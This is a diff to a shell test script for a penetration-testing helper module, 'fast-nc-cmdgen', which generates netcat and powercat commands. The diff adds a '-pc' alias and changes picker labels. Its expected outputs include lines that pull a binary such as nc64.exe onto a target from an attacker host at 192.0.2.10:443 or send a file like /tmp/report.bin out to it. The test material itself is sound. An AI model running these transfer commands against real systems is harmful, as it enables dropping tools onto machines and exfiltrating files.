@@ -190,8 +190,8 @@ grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc32.exe' "${tmp_dir}/t9.out"
 
 # 16. No subcommand prints module usage (both directions); unknown options fail with status 2.
 ii m fast-nc-cmdgen >"${tmp_dir}/t10.out"
-grep -Fx 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
-grep -Fx '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
+grep -Fx 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
+grep -Fx '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
 set +e
 ii m fast-nc-cmdgen upload --shell cmd --bogus >"${tmp_dir}/t11.out" 2>"${tmp_dir}/t11.err"
 t11_status=$?
@@ -215,12 +215,13 @@ II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell bash \
   --nc-path nc --rfile /tmp/report.bin >"${tmp_dir}/d7.out"
 grep -Fx 'nc -q 0 192.0.2.10 443 < /tmp/report.bin' "${tmp_dir}/d7.out"
 
-# 19. --pic single match copies directly (no TUI); clipboard gets the target cmd.
-II_FNC_FREE_PORTS='443' II_CLIP_CMD="cat > ${tmp_dir}/c19" \
+# 19. --pic keyword matching two path labels (nc, powershell-nc) opens the
+# picker; the selection is copied.
+II_FNC_FREE_PORTS='443' II_TEST_SELECT='win/cmd/nc' II_CLIP_CMD="cat > ${tmp_dir}/c19" \
   ii m fast-nc-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic nc \
   >"${tmp_dir}/p19.out" 2>"${tmp_dir}/p19.err"
 [[ ! -s "${tmp_dir}/p19.err" ]]
-grep -Fx 'copied nc to clipboard' "${tmp_dir}/p19.out"
+grep -Fx 'copied win/cmd/nc to clipboard' "${tmp_dir}/p19.out"
 grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe' "${tmp_dir}/c19"
 
 # 20. --pic keyword with no match errors (status 2).
@@ -237,7 +238,7 @@ II_FNC_FREE_PORTS='443' II_TEST_SELECT='power' II_CLIP_CMD="cat > ${tmp_dir}/c21
   ii m fast-nc-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic \
   >"${tmp_dir}/p21.out" 2>"${tmp_dir}/p21.err"
 [[ ! -s "${tmp_dir}/p21.err" ]]
-grep -Fx 'copied power to clipboard' "${tmp_dir}/p21.out"
+grep -Fx 'copied win/cmd/powershell-nc to clipboard' "${tmp_dir}/p21.out"
 grep -Fx 'powershell.exe -NoProfile -Command "nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe"' "${tmp_dir}/c21"
 
 # 22. --connect (TLKC): target listens, Kali dials rhost with a retry loop.
@@ -254,5 +255,13 @@ II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell bash \
   --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/p23.out" 2>"${tmp_dir}/p23.err"
 [[ ! -s "${tmp_dir}/p23.err" ]]
 grep -Fx 'nc 192.0.2.10 443 > /tmp/nc64.exe' "${tmp_dir}/p23.out"
+
+# 24. -pc alias: single match copies directly without the TUI.
+II_FNC_FREE_PORTS='443' II_CLIP_CMD="cat > ${tmp_dir}/c24" \
+  ii m fast-nc-cmdgen upload --shell powershell --lfile "${tmp_dir}/www/nc64.exe" -pc powercat \
+  >"${tmp_dir}/p24.out" 2>"${tmp_dir}/p24.err"
+[[ ! -s "${tmp_dir}/p24.err" ]]
+grep -Fx 'copied win/powershell/powercat to clipboard' "${tmp_dir}/p24.out"
+grep -Fx 'powercat.exe -c 192.0.2.10 -p 443 -o $env:temp\nc64.exe' "${tmp_dir}/c24"
 
 print 'fast-nc-cmdgen contract passed'
